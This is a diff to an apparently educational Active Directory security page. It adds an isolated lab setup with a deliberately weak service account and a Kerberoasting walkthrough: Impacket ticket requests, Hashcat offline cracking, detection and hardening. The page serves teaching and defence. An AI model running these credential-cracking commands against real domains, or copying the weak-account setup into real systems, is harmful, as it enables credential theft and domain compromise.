@@ -40,26 +40,45 @@ Domain admins only log in to domain controllers. Server admins only to servers. 
 
 No Windows Server handy, or on an Apple silicon Mac? See [Setup](../SETUP.md) first. Once you're comfortable, [GOAD](https://github.com/Orange-Cyberdefense/GOAD) is a ready made vulnerable AD lab for a strong machine.
 
-Two VMs on a network with no internet route: a Windows Server evaluation copy as the domain controller and a Windows client. Snapshot both before you start.
+You need two VMs: a **Windows Server** evaluation copy as the domain controller, and a **Windows 10 or 11** client. The client has to be Pro or Enterprise, because Home can't join a domain.
 
-On the server, in an admin PowerShell:
+1. Install both on NAT, let them update, and **activate the server copy while it's online**. An evaluation server that isn't activated within 10 days starts shutting itself down
+2. Switch both to a host only network
+3. Snapshot both
+
+On the server, in an admin PowerShell. Check the adapter's name with `Get-NetAdapter` first:
 
 ```powershell
+New-NetIPAddress -InterfaceAlias "Ethernet" -IPAddress 192.168.56.10 -PrefixLength 24
 Install-WindowsFeature AD-Domain-Services -IncludeManagementTools
 Install-ADDSForest -DomainName "lab.example" -InstallDns
 ```
 
-After the restart, make one weak service account on purpose:
+After the restart, make a normal user, and one weak service account on purpose:
 
 ```powershell
+$user = ConvertTo-SecureString "Lab-Only-Pass-1" -AsPlainText -Force
+New-ADUser -Name "normaluser" -SamAccountName "normaluser" -AccountPassword $user -Enabled $true
+
 $pw = ConvertTo-SecureString "Summer2026!" -AsPlainText -Force
 New-ADUser -Name "svc-sql" -SamAccountName "svc-sql" -AccountPassword $pw -Enabled $true
 Set-ADUser "svc-sql" -ServicePrincipalNames @{Add="MSSQLSvc/db1.lab.example:1433"}
 ```
 
+On the client, point DNS at the server and join. Nearly every "domain not found" error is DNS:
+
+```powershell
+New-NetIPAddress -InterfaceAlias "Ethernet" -IPAddress 192.168.56.20 -PrefixLength 24
+Set-DnsClientServerAddress -InterfaceAlias "Ethernet" -ServerAddresses 192.168.56.10
+Resolve-DnsName lab.example          # should answer 192.168.56.10
+Add-Computer -DomainName "lab.example" -Credential LAB\Administrator -Restart
+```
+
+Log in to the client as `LAB\normaluser`. That's who the attacker is in the next part.
+
 ## Kerberoasting, all three sides
 
-**Attack.** As any normal domain user, ask for the ticket. No special rights needed, and that's the point:
+**Attack.** As `normaluser`, ask for the ticket. No special rights needed, and that's the point:
 
 ```powershell
 Add-Type -AssemblyName System.IdentityModel
@@ -68,7 +87,16 @@ New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken `
 klist
 ```
 
-In a real test, tools such as Impacket or Rubeus save the ticket in a form Hashcat can work on. "Summer2026!" falls quickly. A 30 character random password doesn't.
+Now see why the password matters. From a Linux VM on the same lab network, Impacket asks for the ticket and saves it, and Hashcat guesses against it offline:
+
+```bash
+impacket-GetUserSPNs lab.example/normaluser -dc-ip 192.168.56.10 -request -outputfile ticket.txt
+echo "Summer2026!" > words.txt
+head -c 30 ticket.txt                       # $krb5tgs$23$ is RC4, $krb5tgs$18$ is AES256
+hashcat -m 13100 ticket.txt words.txt       # RC4. For AES256 use -m 19700
+```
+
+The guess works, because the password was in the list. Change it to 30 random characters, ask again, and no list on earth helps. Try AES too and compare the speed Hashcat reports.
 
 **Detect.** Turn on "Audit Kerberos Service Ticket Operations" on the domain controller, then:
 
@@ -106,6 +134,21 @@ Then move them to group managed service accounts, where Windows sets a long rand
 The sync server and its account are as sensitive as a domain controller. Keep cloud admins as cloud only accounts, separate from on site ones, so losing one side doesn't lose both. And keep one or two emergency accounts, stored safely, with an alert on every use.
 
 > The Windows commands on this page are standard Microsoft ones, but they were not run while writing it. If one behaves differently on your version, please open an issue.
+
+## Study this
+
+The page above is the map. This is where the learning happens.
+
+| Resource | Which part | Hours |
+|---|---|---|
+| Microsoft, [best practices for securing AD](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/plan/security-best-practices/best-practices-for-securing-active-directory) | Attractive accounts, least privilege, secure admin hosts | 4 |
+| Active Directory Basics, a beginner room on [TryHackMe](https://tryhackme.com/) | All of it. Check whether it's free when you start | 3 |
+| [adsecurity.org](https://adsecurity.org/) | The posts on Kerberoasting and detection | 3 |
+| Building the lab, Kerberoasting and Lab 11 |  | 10 |
+| **The short version stops here: 20 hours** |  |  |
+| [The Hacker Recipes](https://www.thehacker.recipes/) | The AD section: movement, delegation, certificates | 8 |
+| [BloodHound docs](https://bloodhound.specterops.io/) | Install, collect, read a path | 4 |
+| The one day review, and fixing your worst path |  | 8 |
 
 ## Do this
 
